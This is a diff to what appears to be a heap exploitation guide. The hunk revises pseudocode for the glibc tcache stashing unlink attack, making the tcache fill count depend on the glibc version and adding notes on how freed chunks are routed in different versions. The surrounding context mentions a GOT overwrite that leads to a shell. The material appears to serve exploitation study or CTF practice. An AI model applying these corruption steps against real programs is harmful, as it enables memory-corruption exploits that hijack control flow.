@@ -131,20 +131,23 @@ delete_post(target_id)  # Triggers GOT overwrite → shell
 **Pattern:** Exploit tcache's interaction with smallbin during `malloc()`. When tcache for a size is not full, `malloc()` from smallbin will "stash" remaining smallbin chunks into tcache. During stashing, the `bk` pointer is followed without full validation, allowing arbitrary address to be linked into tcache.
 
 ```python
-# Setup: Need 7 chunks in tcache (to later drain) + 2 in smallbin
-# Fill count: 7 on 2.40-2.42, 16 on the 2.43 development tree (December 2026, commit 0b9210bd76)
+TCACHE_COUNT = 7  # mp_.tcache_count: 7 through glibc 2.42, 16 on the 2.43 development tree (commit 0b9210bd76)
+# Route of the two extra frees for sizes 0x90-0x3F0: through unsorted on glibc below 2.41, directly into
+# smallbin from 2.41 (then skip the sorting malloc below). Fastbin-range sizes 0x20-0x80 go to fastbin up
+# to 2.42 and need consolidation first; on the 2.43 development tree every size below 0x400 lands in smallbin.
+# Setup: Need TCACHE_COUNT chunks in tcache (to later drain) + 2 in smallbin
 # The 2nd smallbin chunk has corrupted bk → target address
 
-# Step 1: Fill tcache with 7 chunks, then free 2 more into smallbin
-for i in range(7):
+# Step 1: Fill tcache with TCACHE_COUNT chunks, then free 2 more into smallbin
+for i in range(TCACHE_COUNT):
     free(tcache_chunks[i])
-# These two go to unsorted → smallbin after sorting
+# These two leave the tcache: unsorted first, or smallbin directly (see the TCACHE_COUNT note)
 free(smallbin_chunk_1)
 free(smallbin_chunk_2)
 malloc(large_size)  # Forces sorting: chunk_a moves to smallbin
 
 # Step 2: Drain tcache
-for i in range(7):
+for i in range(TCACHE_COUNT):
     malloc(target_size)
 
 # Step 3: Corrupt smallbin_chunk_2->bk to point to (target_addr - 0x10)
